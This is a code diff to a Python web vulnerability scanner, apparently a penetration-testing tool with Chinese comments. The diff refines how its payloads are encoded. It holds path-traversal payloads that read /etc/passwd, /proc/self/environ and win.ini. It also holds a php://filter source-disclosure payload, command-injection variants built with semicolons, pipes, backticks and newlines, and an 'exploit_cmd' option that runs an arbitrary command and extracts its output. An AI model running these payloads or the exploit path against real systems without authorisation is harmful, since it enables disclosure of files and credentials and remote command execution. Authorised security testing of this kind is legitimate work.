@@ -15,20 +15,20 @@ import time
 import statistics
 from core.scanner import BaseScanner
 from core.colors import log
-from utils.http import build_url
+from utils.http import Raw, build_url, encode_form
 
 LFI_PAYLOADS = [
     "../../../../etc/passwd",
     "../../../../../etc/passwd",
     "../../../../../../etc/passwd",
-    "..%2F..%2F..%2F..%2Fetc%2Fpasswd",
-    "..%252F..%252F..%252F..%252Fetc%252Fpasswd",
+    Raw("..%2F..%2F..%2F..%2Fetc%2Fpasswd"),   # 预编码：wire 原样
+    Raw("..%252F..%252F..%252F..%252Fetc%252Fpasswd"),  # 双重编码
     "/etc/passwd",
     "....//....//....//....//etc/passwd",
-    "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+    Raw("%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"),
     "..\\..\\..\\..\\windows\\win.ini",
     "C:\\windows\\win.ini",
-    "%2e%2e%5c%2e%2e%5cwindows%5cwin.ini",
+    Raw("%2e%2e%5c%2e%2e%5cwindows%5cwin.ini"),
     "/proc/self/environ",
     "/etc/hosts",
 ]
@@ -63,14 +63,19 @@ BLIND_SLEEP = 5
 
 
 def build_cmd_payloads(cmd: str):
-    """跨 Linux/Windows 的命令拼接变体。"""
+    """跨 Linux/Windows 的命令拼接变体。
+
+    %0a 变体是预编码（Raw）：wire 上原样 %0a、服务端解码成换行；
+    命令本身先 quote，避免空格等字符破坏 Raw 串的单层编码。
+    """
+    from urllib.parse import quote
     return [
         f"; {cmd}",
         f"| {cmd}",
         f"&& {cmd}",
         f"`{cmd}`",
         f"$({cmd})",
-        f"%0a{cmd}",
+        Raw(f"%0a{quote(cmd, safe='')}"),
         f"& {cmd}",
         f";{cmd};",
     ]
@@ -116,7 +121,10 @@ class LFIScanner(BaseScanner):
 
     def _req(self, method, url, params):
         if method == "POST":
-            return self.post(url, data=params)
+            # encode_form 保留 Raw 预编码 payload 的单层编码（见 utils.http.Raw）
+            return self.post(url, data=encode_form(params),
+                             headers={"Content-Type":
+                                      "application/x-www-form-urlencoded"})
         return self.get(build_url(url, params))
 
     # ---------- LFI ----------
@@ -127,7 +135,7 @@ class LFIScanner(BaseScanner):
         for payload in LFI_PAYLOADS:
             test = dict(params); test[pname] = payload
             r = self._req(method, url, test)
-            if not r or not r.text:
+            if r is None or not r.text:
                 continue
             sign = self._match_sig(r.text)
             if not sign:
@@ -149,7 +157,7 @@ class LFIScanner(BaseScanner):
         for target in PHP_FILTER_TARGETS:
             payload = "php://filter/convert.base64-encode/resource=" + target
             r = self._req(method, url, {**params, pname: payload})
-            if not r or not r.text:
+            if r is None or not r.text:
                 continue
             blob = self._b64_text(r.text)
             if not blob:
@@ -197,7 +205,7 @@ class LFIScanner(BaseScanner):
         for payload in build_cmd_payloads("id") + build_cmd_payloads("whoami"):
             test = dict(params); test[pname] = payload
             r = self._req(method, url, test)
-            if not r or not r.text:
+            if r is None or not r.text:
                 continue
             if any(re.search(p, r.text, re.I) for p in CMD_SIGNATURES):
                 log("VULN", f"[命令注入] 参数: {pname} | {payload}")
@@ -227,7 +235,7 @@ class LFIScanner(BaseScanner):
         cmd = getattr(self.config, "exploit_cmd", "id") or "id"
         for payload, start, end in build_marked_command(cmd):
             r = self._req(method, url, {**params, pname: payload})
-            if not r or not r.text:
+            if r is None or not r.text:
                 continue
             m = re.search(re.escape(start) + r"(.*?)" + re.escape(end),
                           r.text, re.S)
